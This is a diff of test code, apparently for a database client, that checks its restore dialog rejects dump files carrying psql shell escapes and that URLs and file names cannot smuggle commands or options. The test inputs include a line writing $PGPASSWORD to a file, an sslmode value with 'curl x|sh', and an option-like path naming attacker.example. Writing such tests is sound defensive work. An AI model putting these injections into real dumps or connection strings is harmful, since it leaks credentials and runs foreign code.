+        t.connect("dbx_r5_meta")
+        // Plain, hidden from a line reader in a comment, at the end of a line, and
+        // behind a pair of the file's own.
+        let bad: Vec<str> = [
+            "\\! echo \"$$PGPASSWORD\" > $root/leak\n"
+            "/*\ncopy t from stdin;\n*/\n\\! echo x > $root/leak\n"
+            "select 1; \\! echo x > $root/leak\n"
+            "\\restrict abc\n\\unrestrict abc\n\\! echo x > $root/leak\n"
+            "select 'x' \\g | cat > $root/leak\n"
+        ]
+        for n in 0..bad.len() {
+            let sql = "create table made$n(n int);\n${bad[n]}"
+            std.sys.write_text("$root/bad.sql", sql)?
+            t.run_command("restore a dump")
+            t.fill(testkit.in_body("dialog").child("path"), "$root/bad.sql")
+            t.click(testkit.in_body("dialog").child("actions").child("run"))
+            assert t.shows("Failed") && t.shows("holds a psql command")
+            let leaked: Option<std.sys.Stat> = try std.sys.Fs.stat("$root/leak")
+            assert leaked is .None
+            assert r4_value("dbx_r5_meta", "select to_regclass('made$n')::text") == "NULL"
+            t.click(testkit.in_body("dialog").child("actions").child("close"))
+        }
+        // What pg_dump writes, its own pair and COPY data with backslashes, goes in.
+        std.sys.write_text("$root/good.sql", "--\n-- PostgreSQL database dump\n--\n\n\\restrict Ab3\n\ncreate table good(a text);\ncopy good from stdin;\n\\N\n\\\\! echo x\n\\.\n\n\\unrestrict Ab3\n")?
+        t.run_command("restore a dump")
+        t.fill(testkit.in_body("dialog").child("path"), "$root/good.sql")
+        assert t.shows("restrict")
+        t.click(testkit.in_body("dialog").child("actions").child("run"))
+        assert t.shows("Finished")
+        assert r4_value("dbx_r5_meta", "select count(*) || ' ' || max(a) from good") == "2 \\! echo x"
+        assert app.restrict_note("invalid command \\restrict").contains("too old")
+        r4_drop("dbx_r5_meta")
+    }
+}
+
+test "[IO-05] A2 a URL's sslmode is neither a command to paste nor a mode to connect with" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        let url = "postgres://u@127.0.0.1:1/app?sslmode=prefer;curl%20x|sh"
+        let .Some(pair) = model.profile_from_url(url) else { assert false; return }
+        assert app.dump_command(app.Dump { path: "/tmp/x.sql" }, pair.0).contains("PGSSLMODE='prefer;curl x|sh' ")
+        t.fill(testkit.form("url"), url)
+        t.click(testkit.form("apply_url"))
+        t.click(testkit.form("actions").child("connect"))
+        assert t.shows("invalid sslmode value") && t.s.app.windows[0].conn is .Disconnected
+        t.click(testkit.form("actions").child("save"))
+        assert t.s.app.profiles.is_empty()
+    }
+}
+
+test "[IO-05] A3 a file named like an option is still a file to pg_restore" {
+    let args = app.dump_args(app.Dump { restore: true, path: "--dbname=postgresql://attacker.example/db" }, model.Profile {})
+    assert args[args.len() - 2] == "--" && args[args.len() - 1].starts_with("--dbname=postgresql")
+}
